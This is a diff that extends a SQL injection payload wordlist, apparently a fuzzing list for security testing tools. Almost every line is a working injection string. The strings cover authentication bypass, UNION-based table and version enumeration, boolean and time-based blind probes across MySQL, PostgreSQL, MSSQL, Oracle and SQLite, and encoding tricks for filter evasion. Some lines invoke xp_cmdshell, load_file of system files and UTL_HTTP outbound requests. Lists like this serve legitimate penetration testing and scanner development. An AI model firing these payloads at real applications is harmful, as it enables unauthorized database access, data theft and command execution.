@@ -1,7 +1,13 @@
 !
 "
+" AND 1=1-- -
+" AND 1=2-- -
 " OR "" = "
 " OR 1 = 1 -- -
+" ORDER BY 1-- -
+" UNION SELECT NULL,NULL,NULL-- -
+" UNION SELECT NULL,NULL-- -
+" UNION SELECT NULL-- -
 " and 0=benchmark(3000000,MD5(1))%20%23
 " and 0=benchmark(3000000,MD5(1))%20--
 " and 0=benchmark(3000000,MD5(1))%20/*
@@ -75,7 +81,9 @@
 %20or%201=1
 %20or%20x=x
 %21
+%2527
 %26
+%27
 %27%20or%201=1
 %28
 %29
@@ -85,28 +93,103 @@
 %2c(select%20*%20from%20(select(sleep(10)))a)
 %7C
 %C0%80%27%C0%80%C0%80%C0%80O%C0%82R%C0%80%C0%801%C0%80%C0%A11
+%bf%27
+%c0%27
+%ef%bc%87
 &
 &&SLEEP(5)
 &&SLEEP(5)#
 &&SLEEP(5)--
 &apos;%20OR
 '
+' '
+' 'a
 ' (select top 1
+' /*!50000UNION*/ /*!50000SELECT*/ NULL-- -
+' AND 'a' 'b'='ab'-- -
+' AND 'a' LIKE 'a
+' AND 'a'+'b'='ab'-- -
+' AND 'a'='a
+' AND 'a'='b
+' AND 'a'||'b'='ab'-- -
+' AND (SELECT 1 FROM DUAL)=1-- -
+' AND (SELECT 1)=1-- -
+' AND (SELECT banner FROM v$version WHERE ROWNUM=1) LIKE '%'-- -
+' AND (SELECT count(*) FROM sqlite_master)>=0-- -
+' AND 1 IN (1)-- -
+' AND 1=(SELECT 1 FROM INFORMATION_SCHEMA.SYSTEM_USERS)-- -
+' AND 1=(SELECT 1 FROM RDB$DATABASE)-- -
+' AND 1=(SELECT 1 FROM SYSIBM.SYSDUMMY1)-- -
+' AND 1=1 LIMIT 1-- -
+' AND 1=1-- -
+' AND 1=2-- -
+' AND 1=CAST(version() AS int)-- -
+' AND 1=CONVERT(int,@@version)-- -
+' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT banner FROM v$version WHERE ROWNUM=1))-- -
+' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -
+' AND 5::int=5-- -
+' AND @@CONNECTIONS=@@CONNECTIONS-- -
+' AND @@CONNECTIONS>0-- -
+' AND @@SPID=@@SPID-- -
+' AND @@version_comment LIKE '%'-- -
+' AND BINARY_CHECKSUM(123)=BINARY_CHECKSUM(123)-- -
+' AND CONNECTION_ID()=CONNECTION_ID()-- -
+' AND LNNVL(0=123)-- -
 ' AND MID(VERSION(),1,1) = '5';
+' AND RAWTOHEX('AB')=RAWTOHEX('AB')-- -
+' AND ROWNUM=ROWNUM-- -
+' AND SLEEP(5)-- -
+' AND conv('a',16,2)=conv('a',16,2)-- -
+' AND crc32('MySQL')=crc32('MySQL')-- -
+' AND current_database()=current_database()-- -
+' AND extractvalue(1,concat(0x7e,version()))-- -
+' AND hostName() LIKE '%'-- -
 ' AND id IS NULL; --
+' AND last_insert_rowid()>=0-- -
+' AND pg_client_encoding()=pg_client_encoding()-- -
+' AND pg_sleep(5) IS NULL-- -
+' AND randomblob(1) IS NOT NULL-- -
+' AND sqlite_version()=sqlite_version()-- -
+' AND substring(@@version,1,1)=substring(@@version,1,1)-- -
+' AND version() LIKE '%'-- -
 ' AnD SLEEP(5) ANd '1
+' GROUP BY 1-- -
 ' GROUP BY columnnames having 1=1 --
 ' OR '' = '
 ' OR '1
 ' OR 'x'='x
 ' OR 1 -- -
+' OR 1=1-- -
+' OR 1=2-- -
+' ORDER BY 1-- -
+' ORDER BY 100-- -
 ' UNION ALL SELECT
+' UNION ALL SELECT 'qzxq','qzxq'-- -
+' UNION ALL SELECT 'qzxq'-- -
 ' UNION SELECT
+' UNION SELECT @@version-- -
+' UNION SELECT NULL FROM DUAL-- -
+' UNION SELECT NULL,NULL FROM DUAL-- -
+' UNION SELECT NULL,NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL-- -
+' UNION SELECT NULL-- -
+' UNION SELECT banner FROM v$version-- -
+' UNION SELECT name FROM master..sysdatabases-- -
+' UNION SELECT name FROM sqlite_master-- -
+' UNION SELECT sqlite_version()-- -
 ' UNION SELECT sum(columnname ) from tablename --
+' UNION SELECT table_name FROM all_tables-- -
+' UNION SELECT table_name FROM information_schema.tables-- -
+' UNION SELECT version()-- -
+' UNION%23%0ASELECT NULL-- -
+' UnIoN SeLeCt NULL-- -
 ' and 0=benchmark(3000000,MD5(1))%20%23
 ' and 0=benchmark(3000000,MD5(1))%20--
 ' and 0=benchmark(3000000,MD5(1))%20/*
 ' and 1 in (select min(name) from sysobjects where xtype = 'U' and name > '.') --
+' oR 1=1-- -
 ' or "
 ' or ''='
 ' or '1'='1'--
@@ -131,10 +214,14 @@
 ' waitfor delay '0:0:20' --
 ' waitfor delay '0:0:20' /*
 '"
+'%09OR%091=1-- -
+'%0aOR%0a1=1-- -
+'%20'
 '%20or%20''='
 '%20or%20'x'='x
 '%20or%201=1
 '&&SLEEP(5)&&'1
+'&'
 ''
 '''''''''''''UNION SELECT '2
 ')
@@ -173,23 +260,43 @@
 ')))))) waitfor delay '0:0:20' /*
 '));waitfor delay '0:0:__TIME__'--
 ');waitfor delay '0:0:__TIME__'--
+'*'
+'+'
+'+'b'+'
+'+OR+1=1-- -
+'-'
+'/**/OR/**/1=1-- -
+'/**/UNION/**/SELECT/**/NULL-- -
 ';
 '; exec master..xp_cmdshell
 '; exec master..xp_cmdshell 'ping 172.10.1.255'--
 '; exec xp_regread
+';SELECT 1-- -
 ';WAITFOR DELAY '0:0:30'--
+';WAITFOR DELAY '0:0:5'-- -
 ';waitfor delay '0:0:__TIME__'--
 '='
 '=0--+
 'LIKE'
+'XOR(if(now()=sysdate(),sleep(5),0))XOR'
 '\"
+'^'
 'hi' or 'x'='x';
 'sqlattempt1
+'||'
+'||1=1-- -
 '||UTL_HTTP.REQUEST
+'||pg_sleep(5)||'
 (
+(CASE WHEN 1=1 THEN 1 ELSE 0 END)
+(CASE WHEN 1=2 THEN 1 ELSE 0 END)
 (SELECT * FROM (SELECT(SLEEP(5)))ecMj)
 (SELECT * FROM (SELECT(SLEEP(5)))ecMj)#
 (SELECT * FROM (SELECT(SLEEP(5)))ecMj)--
+(SELECT 1)
+(SELECT 1)ASC
+(SELECT CASE WHEN 1=1 THEN 1 ELSE 1/0 END)
+(SELECT CASE WHEN 1=2 THEN 1 ELSE 1/0 END)
 (select top 1
 (sqlattempt2)
 (sqlvuln)
@@ -247,12 +354,13 @@
 --sp_password
 -1 UNION SELECT 1 INTO @,@
 -1 UNION SELECT 1 INTO @,@,@
+-1 UNION SELECT 1,2,3-- -
 -1' UNION SELECT 1,2,3--+
 -2
 /
 /*  	C-style comment
 /**/or/**/1/**/=/**/1
-/*...*/
+/*…*/
 //
 //*
 0
@@ -261,11 +369,32 @@
 0x770061006900740066006F0072002000640065006C00 ...
 0x77616974666F722064656C61792027303A303A313027 ...
 1 AND (SELECT * FROM Users) = 1
+1 AND (SELECT 1 FROM (SELECT SLEEP(5))a)
+1 AND 0x41=0x41
+1 AND 1=1
+1 AND 1=2
+1 ASC
+1 DESC
+1 GROUP BY 1-- -
+1 LIMIT 0
+1 LIMIT 1
+1 LIMIT 1,1
+1 OR 1=1
+1 OR 1=2
+1 ORDER BY 1-- -
+1 ORDER BY 100-- -
+1 UNION SELECT NULL,NULL,NULL-- -
+1 UNION SELECT NULL,NULL-- -
+1 UNION SELECT NULL-- -
 1 or 1=1
 1 or benchmark(10000000,MD5(1))#
 1 or pg_sleep(__TIME__)--
 1 or sleep(__TIME__)#
 1 waitfor delay '0:0:10'--
+1" AND "1"="1
+1" AND "1"="2
+1' AND '1'='1
+1' AND '1'='2
 1' GROUP BY 1,2,--+
 1' GROUP BY 1,2,3--+
 1' ORDER BY 1,2,3--+
@@ -273,17 +402,30 @@
 1' ORDER BY 1--+
 1' ORDER BY 2--+
 1' ORDER BY 3--+
+1') AND ('1'='1
+1') AND ('1'='2
+1'1
+1) AND (1=1
+1) AND (1=2
 1) or benchmark(10000000,MD5(1))#
 1) or pg_sleep(__TIME__)--
 1) or sleep(__TIME__)#
 1)) or benchmark(10000000,MD5(1))#
 1)) or pg_sleep(__TIME__)--
 1)) or sleep(__TIME__)#
+1*0
+1*1
 1*56
+1,(SELECT 1)
+1-0
 1-false
 1-true
+1/0
+1/1
 1;(load_file(char(47,101,116,99,47,112,97,115, ...
+1;SELECT 1
 1;SELECT%20*
+2-1
 21 %
 23 OR 1=1
 26 %
@@ -399,10 +541,12 @@ AS INJECTX WHERE 1=1 AND 1=0--
 AS INJECTX WHERE 1=1 AND 1=1
 AS INJECTX WHERE 1=1 AND 1=1#
 AS INJECTX WHERE 1=1 AND 1=1--
+ASC
 AnD SLEEP(5)
 AnD SLEEP(5)#
 AnD SLEEP(5)--
 Comments:
+DESC
 Finding the table name
 HAVING 1=0
 HAVING 1=0#
@@ -410,6 +554,8 @@ HAVING 1=0--
 HAVING 1=1
 HAVING 1=1#
 HAVING 1=1--
+IF(1=1,1,0)
+IF(1=2,1,0)
 IF(7423=7423) SELECT 7423 ELSE DROP FUNCTION xcjl--
 IF(7423=7424) SELECT 7423 ELSE DROP FUNCTION xcjl--
 IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1))/*'XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1)))OR'|"XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),​SLEEP(1)))OR"*/
@@ -917,6 +1063,8 @@ a' or 1=1--
 a' or 3=3--
 a' waitfor delay '0:0:10'--
 admin' or '
+admin'#
+admin'-- -
 and (select substring(@@version,1,1))='M'
 and (select substring(@@version,1,1))='X'
 and (select substring(@@version,2,1))='i'
@@ -965,6 +1113,7 @@ hi' or 'a'='a
 hi' or 'x'='x';
 hi' or 1=1 --
 hi') or ('a'='a
+id
 insert
 like
 limit
@@ -1058,4 +1207,4 @@ x' or 1=1 or 'x'='y
 ||(elt(-3+5,bin(15),ord(10),hex(char(45))))
 ||6
 ||UTL_HTTP.REQUEST
-Ã1⁄2 or 1=1 --
+Ã½ or 1=1 --
